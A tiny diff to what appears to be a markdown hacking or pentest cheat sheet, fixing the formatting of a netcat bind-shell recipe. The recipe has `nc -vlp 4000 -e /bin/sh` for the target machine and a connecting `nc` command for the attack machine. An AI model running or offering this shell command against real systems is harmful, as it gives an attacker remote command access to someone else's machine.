@@ -57,4 +57,4 @@
 * Target machine:
   * `nc -vlp 4000 -e /bin/sh`
 * Attack machine:
-  * \`nc -v \<ip\> \<port\>
+  * `nc -v <ip> <port>`
